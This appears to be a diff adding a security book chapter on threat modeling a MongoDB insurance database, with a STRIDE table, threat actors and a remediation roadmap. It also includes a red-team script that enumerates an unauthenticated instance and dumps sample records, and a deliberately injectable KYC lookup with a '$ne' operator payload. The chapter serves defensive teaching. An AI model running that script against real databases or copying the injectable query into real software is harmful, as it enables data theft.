@@ -1,0 +1,90 @@
+# Threat Modeling and Attack Surface {#sec-ch02}
+
+## Applying STRIDE to the Insurance Database {#sec-ch02-stride}
+
+| Threat Category | Specific Vector in Woodgrove Context | Business & Regulatory Impact | Technical Mitigation |
+| :--- | :--- | :--- | :--- |
+| **Spoofing** | Microservice impersonation over unencrypted TCP. | Theft of customer identity records; regulatory fines under GDPR. | Mutual TLS (mTLS) with client certificates; X.509 Auth (Ch. 3, 4). |
+| **Tampering** | Rogue DBA modifying SEPA IBANs directly in storage files. | Financial loss via fraudulent pension payouts; loss of audit integrity. | Client-Side Field Level Encryption (CSFLE); Change Stream alerting (Ch. 6, 14). |
+| **Repudiation** | Unauthenticated administrative changes executed without logging. | Inability to satisfy regulatory compliance mandates or prove breach source. | Targeted Audit Logging to WORM storage; syslog integration (Ch. 13). |
+| **Information Disclosure** | Memory dump or storage snapshot exfiltration containing PHI. | Massive data exposure; notification mandates under GDPR Art. 33. | WiredTiger Encryption at Rest; Queryable Encryption (Ch. 3, 7). |
+| **Denial of Service** | Unindexed regex queries on high-cardinality identity collections. | Outage of front-end KYC and claims management portals. | Index discipline; granular RBAC restricting full collection scans (Ch. 5, 12). |
+| **Elevation of Privilege** | Exploiting overly permissive default roles (`readWriteAnyDatabase`). | Complete cluster compromise; unauthorized access to all business units. | Custom granular RBAC roles; Least Privilege enforcement (Ch. 5). |
+
+## The Four Threat Actors {#sec-ch02-actors}
+
+```text
++-----------------------------------------------------------------------------------+
+|                                 ATTACK SURFACES                                   |
++---------------------------+--------------------------+----------------------------+
+| Threat Actor              | Primary Vector           | Target Domain              |
++---------------------------+--------------------------+----------------------------+
+| 1. Insider Threat         | Direct SSH / Root DB     | Raw .wt Files / RAM Cache  |
+| 2. Microservice Compromise| SSRF / RCE on KYC Portal | Plaintext Driver Connection|
+| 3. Infrastructure Thief   | Network Sniffing / MitM  | Unencrypted TCP Port 27017 |
+| 4. Application Attacker   | BSON Injection / NoSQL   | Application API Endpoints  |
++---------------------------+--------------------------+----------------------------+
+```
+
+::: {.callout-note title="MongoDB Atlas Equivalent"}
+In cloud environments, threat actors exploit exposed management interfaces, over-privileged API keys, or overly broad network access lists (`0.0.0.0/0`) combined with excessive permissions granted to default `atlasAdmin` database users.
+:::
+
+## Red Team Lab 1: Reconnaissance and Exfiltration {#sec-ch02-lab1}
+
+`redteam_exfil.py`:
+
+```python
+from pymongo import MongoClient
+
+def execute_recon():
+    # Connecting to unauthenticated default instance
+    client = MongoClient("mongodb://localhost:27017/", serverSelectionTimeoutMS=2000)
+    dbs = client.list_database_names()
+    print(f"[+] Discovered Databases: {dbs}")
+
+    for db_name in dbs:
+        if db_name in ["admin", "config", "local"]:
+            continue
+        db = client[db_name]
+        for coll_name in db.list_collection_names():
+            sample = db[coll_name].find_one()
+            print(f"[!] Exfiltrated sample from {db_name}.{coll_name}: {sample}")
+
+if __name__ == "__main__":
+    execute_recon()
+```
+
+## Red Team Lab 2: NoSQL Injection on KYC Lookup {#sec-ch02-lab2}
+
+Vulnerable back-end endpoint implementation:
+
+```python
+# VULNERABLE CODE - DO NOT USE IN PRODUCTION
+def kyc_lookup_vulnerable(user_input_tax_id):
+    # Attacker passes: {"$ne": ""}
+    query = {"tax_id": user_input_tax_id}
+    return db.customers.find(query)
+```
+
+**Blue Team Remediation (Pydantic v2 Defense):**
+
+```python
+from pydantic import BaseModel, Field, field_validator
+import re
+
+class CustomerLookupRequest(BaseModel):
+    tax_id: str = Field(...)
+
+    @field_validator("tax_id")
+    @classmethod
+    def validate_tax_id(cls, v: str) -> str:
+        # Strict alphanumeric regex enforcement prevents operator injection
+        if not re.match(r"^[A-Z0-9]{9,16}$", v):
+            raise ValueError("Invalid Tax ID format.")
+        return v
+```
+
+## Mitigation Roadmap {#sec-ch02-roadmap}
+
+To systematically mitigate these vectors, subsequent chapters establish defense in depth across network encryption (Ch. 3), strong identity (Ch. 4, 5), application-layer cryptography (Ch. 6, 7, 8), structural obfuscation (Ch. 9, 10), and proactive security telemetry (Ch. 13, 14).
